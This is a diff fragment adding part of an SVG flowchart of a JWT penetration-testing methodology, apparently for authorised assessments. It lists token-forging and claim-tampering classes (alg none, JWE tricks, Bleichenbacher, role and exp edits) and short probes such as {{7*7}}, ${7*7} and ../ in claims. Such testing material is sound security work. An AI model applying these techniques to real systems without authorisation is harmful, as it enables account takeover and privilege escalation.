+<rect x="790" y="1255" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="790" y="1255" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="806" y="1279" fill="#dffaf6" font-size="15" font-weight="700">Transport &amp; storage</text>
+<text x="806" y="1297" fill="#b9b0c8" font-size="10">token in URL (Referer, logs) /</text>
+<text x="806" y="1310" fill="#b9b0c8" font-size="10">localStorage + XSS / cookie</text>
+<text x="806" y="1323" fill="#b9b0c8" font-size="10">HttpOnly,Secure,SameSite / cookie v…</text>
+<rect x="1030" y="885" width="220" height="60" rx="11" fill="#15303a" stroke="#6bf0ff" stroke-width="2"/>
+<rect x="1030" y="885" width="5" height="60" rx="2.5" fill="#6bf0ff"/>
+<text x="1046" y="909" fill="#eafcff" font-size="15" font-weight="700">JWE (5 segments)</text>
+<text x="1046" y="927" fill="#b9b0c8" font-size="10">header.encrypted_key.iv.ciphertext.tag</text>
+<rect x="1030" y="985" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1030" y="985" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1046" y="1009" fill="#dffaf6" font-size="15" font-weight="700">Inner alg none</text>
+<text x="1046" y="1027" fill="#b9b0c8" font-size="10">encrypt an unsigned inner JWT to the</text>
+<text x="1046" y="1040" fill="#b9b0c8" font-size="10">server enc key (use:enc in JWKS)</text>
+<rect x="1030" y="1075" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1030" y="1075" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1046" y="1099" fill="#dffaf6" font-size="15" font-weight="700">RSA1_5 / ECDH-ES</text>
+<text x="1046" y="1117" fill="#b9b0c8" font-size="10">Bleichenbacher padding oracle /</text>
+<text x="1046" y="1130" fill="#b9b0c8" font-size="10">invalid-curve / DoS (PBES2 p2c, zip</text>
+<text x="1046" y="1143" fill="#b9b0c8" font-size="10">bomb) ONLY with written client…</text>
+<rect x="1340" y="427" width="200" height="76" rx="11" fill="#38152a" stroke="#ff5c8a" stroke-width="2"/>
+<rect x="1340" y="427" width="5" height="76" rx="2.5" fill="#ff5c8a"/>
+<text x="1356" y="451" fill="#ffe6ef" font-size="15" font-weight="700">Accepted?</text>
+<text x="1356" y="469" fill="#b9b0c8" font-size="10">jwt_scan compares status +</text>
+<text x="1356" y="482" fill="#b9b0c8" font-size="10">length vs baseline.</text>
+<text x="1356" y="495" fill="#b9b0c8" font-size="10">scan_report.json lists the…</text>
+<rect x="1600" y="395" width="224" height="128" rx="11" fill="#24220f" stroke="#d9c27a" stroke-width="2" stroke-dasharray="7 5"/>
+<rect x="1600" y="395" width="5" height="128" rx="2.5" fill="#d9c27a"/>
+<text x="1616" y="419" fill="#f7f0d6" font-size="15" font-weight="700">Try next class</text>
+<text x="1616" y="437" fill="#b9b0c8" font-size="10">Rejected everywhere? Check token</text>
+<text x="1616" y="450" fill="#b9b0c8" font-size="10">placement, cookie vs header, other</text>
+<text x="1616" y="463" fill="#b9b0c8" font-size="10">services using the same issuer.</text>
+<rect x="1330" y="575" width="220" height="60" rx="11" fill="#123222" stroke="#7cffb2" stroke-width="2"/>
+<rect x="1330" y="575" width="5" height="60" rx="2.5" fill="#7cffb2"/>
+<text x="1346" y="599" fill="#dcffe9" font-size="15" font-weight="700">Re-run with --forge</text>
+<text x="1346" y="617" fill="#b9b0c8" font-size="10">jwt_payloads.py --forge</text>
+<text x="1346" y="630" fill="#b9b0c8" font-size="10">none/secret/jwk/jku --none-alg NoNe…</text>
+<rect x="1330" y="705" width="220" height="60" rx="11" fill="#123222" stroke="#7cffb2" stroke-width="2"/>
+<rect x="1330" y="705" width="5" height="60" rx="2.5" fill="#7cffb2"/>
+<text x="1346" y="729" fill="#dcffe9" font-size="15" font-weight="700">Claim tampering</text>
+<text x="1346" y="747" fill="#b9b0c8" font-size="10">Every variant signed with the method</text>
+<text x="1346" y="760" fill="#b9b0c8" font-size="10">that worked.</text>
+<rect x="1600" y="615" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1600" y="615" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1616" y="639" fill="#dffaf6" font-size="15" font-weight="700">Identity &amp; role</text>
+<text x="1616" y="657" fill="#b9b0c8" font-size="10">sub/email/uid -&gt; other user, admin,</text>
+<text x="1616" y="670" fill="#b9b0c8" font-size="10">0, 1, -1, '1', [1], null / role -&gt;</text>
+<text x="1616" y="683" fill="#b9b0c8" font-size="10">admin, ADMIN, *, [admin] / isAdmin…</text>
+<rect x="1600" y="705" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1600" y="705" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1616" y="729" fill="#dffaf6" font-size="15" font-weight="700">exp / nbf / iat</text>
+<text x="1616" y="747" fill="#b9b0c8" font-size="10">exp +10y / removed / 0 / null /</text>
+<text x="1616" y="760" fill="#b9b0c8" font-size="10">'string' / float / overflow / -1 /</text>
+<text x="1616" y="773" fill="#b9b0c8" font-size="10">past (must fail) / nbf,iat future</text>
+<rect x="1600" y="795" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1600" y="795" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1616" y="819" fill="#dffaf6" font-size="15" font-weight="700">aud / iss / jti</text>
+<text x="1616" y="837" fill="#b9b0c8" font-size="10">aud [] and [''] (CVE-2020-26160) /</text>
+<text x="1616" y="850" fill="#b9b0c8" font-size="10">other service / iss removed,</text>
+<text x="1616" y="863" fill="#b9b0c8" font-size="10">foreign, trailing slash / jti…</text>
+<rect x="1600" y="885" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1600" y="885" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1616" y="909" fill="#dffaf6" font-size="15" font-weight="700">Dup keys / unicode</text>
+<text x="1616" y="927" fill="#b9b0c8" font-size="10">{role:user,...,role:admin} both</text>
+<text x="1616" y="940" fill="#b9b0c8" font-size="10">orders / \u0061dmin / escaped key</text>
+<text x="1616" y="953" fill="#b9b0c8" font-size="10">name / ADMIN / 'admin ' /…</text>
+<rect x="1600" y="975" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1600" y="975" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1616" y="999" fill="#dffaf6" font-size="15" font-weight="700">2nd-order injection</text>
+<text x="1616" y="1017" fill="#b9b0c8" font-size="10">SQLi / SSTI {{7*7}} ${7*7} / XSS /</text>
+<text x="1616" y="1030" fill="#b9b0c8" font-size="10">../ in username, email, name, tenant</text>
+<text x="1616" y="1043" fill="#b9b0c8" font-size="10">claims</text>
+<rect x="1330" y="885" width="220" height="60" rx="11" fill="#33280e" stroke="#ffd166" stroke-width="2"/>
+<rect x="1330" y="885" width="5" height="60" rx="2.5" fill="#ffd166"/>
+<text x="1346" y="909" fill="#fff3d4" font-size="15" font-weight="700">Write the finding</text>
+<text x="1346" y="927" fill="#b9b0c8" font-size="10">tiny-auditor + no-aispeak. Impact =</text>
+<text x="1346" y="940" fill="#b9b0c8" font-size="10">account takeover / privilege…</text>
+<text x="70" y="1365" fill="#b9b0c8" font-size="12" font-weight="600">legend</text>
+<rect x="132" y="1354" width="14" height="14" rx="3" fill="#ff5c8a" opacity="0.9"/>
+<text x="152" y="1365" fill="#b9b0c8" font-size="12">auth bypass</text>
+<rect x="245" y="1354" width="14" height="14" rx="3" fill="#ffd166" opacity="0.9"/>
+<text x="265" y="1365" fill="#b9b0c8" font-size="12">weak secret</text>
+<rect x="358" y="1354" width="14" height="14" rx="3" fill="#c792ea" opacity="0.9"/>
+<text x="378" y="1365" fill="#b9b0c8" font-size="12">parser trick</text>
+<rect x="478" y="1354" width="14" height="14" rx="3" fill="#6bf0ff" opacity="0.9"/>
+<text x="498" y="1365" fill="#b9b0c8" font-size="12">logic / JWE</text>
+<rect x="591" y="1354" width="14" height="14" rx="3" fill="#7cffb2" opacity="0.9"/>
+<text x="611" y="1365" fill="#b9b0c8" font-size="12">re-forge + claims</text>
+</svg>
